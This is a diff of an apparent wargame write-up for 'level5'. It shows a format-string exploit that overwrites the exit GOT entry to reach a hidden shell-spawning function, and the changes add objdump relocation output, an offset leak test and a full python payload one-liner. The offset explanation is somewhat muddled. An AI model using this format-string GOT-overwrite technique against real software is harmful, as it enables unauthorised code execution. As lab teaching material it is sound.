@@ -99,6 +99,8 @@ This allows the attacker to:
 
 ### Hidden Function
 
+Look at disassembly to find the Hidden Function.
+
 ```bash
 objdump -d level5
 ```
@@ -146,21 +148,31 @@ The function to execute is:
 
 ### GOT Entry to Overwrite
 
+Look at dynamic relocation records to find exit entry.
+
+```bash
+objdump -R level5
+```
+
+```bash
+DYNAMIC RELOCATION RECORDS
+OFFSET   TYPE              VALUE 
+08049814 R_386_GLOB_DAT    __gmon_start__
+08049848 R_386_COPY        stdin
+08049824 R_386_JUMP_SLOT   printf
+08049828 R_386_JUMP_SLOT   _exit
+0804982c R_386_JUMP_SLOT   fgets
+08049830 R_386_JUMP_SLOT   system
+08049834 R_386_JUMP_SLOT   __gmon_start__
+08049838 R_386_JUMP_SLOT   exit
+0804983c R_386_JUMP_SLOT   __libc_start_main
+```
+
 The `exit` GOT entry is located at:
 
 ```text
 0x08049838
 ```
-
-### Stack Offset
-
-The correct stack offset is:
-
-```text
-4
-```
-
-This was determined through reverse engineering and a leak test such as `AAAA.%x...`.
 
 ---
 
@@ -172,13 +184,13 @@ Example input:
 
 ```bash
 ./level5
-AAAA.%x.%x.%x.%x.%x.%x.%x.%x
+AAAA 0 %x 1 %x 2 %x 3 %x 4 %x 5 %x 6 %x 7 %x
 ```
 
 The output confirms that our input is located at stack position:
 
 ```text
-4
+3
 ```
 
 Therefore, the correct offset is:
@@ -187,13 +199,19 @@ Therefore, the correct offset is:
 4
 ```
 
+> **Why the offset is 4: The 4th format specifier (the one following the literal "3 ") printed our input. Because our exploit payload will place two 4-byte target addresses at the very beginning of the format string, those 8 bytes will occupy the space of the 4th and 5th arguments on the stack. This means our data arguments effectively align at stack offsets 4 and 5 for direct parameter access (e.g., using %4$hn and %5$hn).
+
+
 ---
 
 ## Step 5 – Analyze Write Strategy
 
-Directly writing `0x080484a4` in one operation is not practical.
+Specifically, when printf processes a %n specifier, it calculates the total number of characters it has successfully printed up to that exact point. It then takes that integer value and writes it into the memory address provided by the current argument on the stack.
 
-Therefore, the value is split into two 2-byte writes using `%hn`.
+Direct writing of `0x080484a4` using a single standard `%n` specifier is not feasible. To write that value as a single integer, `printf` would have to output 134,513,828 bytes of padding, which causes massive memory overhead, network timeouts, or program crashes.
+
+To circumvent this, the target value is split into two 2-byte chunks using the `%hn` (half-word) length modifier, which writes a 16-bit unsigned short instead of a 32-bit integer.
+
 
 ### Value Breakdown
 
@@ -277,17 +295,17 @@ The payload uses:
 
 | Component | Purpose |
 |---|---|
-| `\x38\x98\x04\x08` | Address of `exit@GOT` |
-| `\x3a\x98\x04\x08` | Address of `exit@GOT + 2` |
-| `%33948c` | Padding for first half-write |
+| `\x38\x98\x04\x08` | Lower 2 bytes of Address of `exit@GOT` | Offset 4 (`%4$`) |
+| `\x3a\x98\x04\x08` | Upper 2 bytes of Address of `exit@GOT` | Offset 5 (`%5$`) |
+| `%33948c` | Generates 33948characters of padding | Points to  Lower 2 bytes|
 | `%4$hn` | Write lower 2 bytes |
-| `%33632c` | Padding for second half-write |
+| `%33632c` | Generates 33632characters of padding | Points to  Upper 2 bytes |
 | `%5$hn` | Write upper 2 bytes |
 
 Final payload:
 
 ```bash
-(python -c 'import sys; sys.stdout.write("\x38\x98\x04\x08\x3a\x98\x04\x08%33948c%4$hn%33632c%5$hn")'; cat -) | ./level5
+(python -c 'import sys; sys.stdout.write("\x38\x98\x04\x08\x3a\x98\x04\x08%33948c%4$hn%33632c%5$hn")'; cat) | ./level5
 ```
 
 ---
@@ -297,10 +315,10 @@ Final payload:
 Run the payload in the terminal:
 
 ```bash
-(python -c 'import sys; sys.stdout.write("\x38\x98\x04\x08\x3a\x98\x04\x08%33948c%4$hn%33632c%5$hn")'; cat -) | ./level5
+(python -c 'import sys; sys.stdout.write("\x38\x98\x04\x08\x3a\x98\x04\x08%33948c%4$hn%33632c%5$hn")'; cat) | ./level5
 ```
 
-Because `o` spawns a shell, keep standard input open with `cat -` so interaction continues after the overwrite succeeds.
+Because `o` spawns a shell, keep standard input open with `cat` so interaction continues after the overwrite succeeds.
 
 ---
 
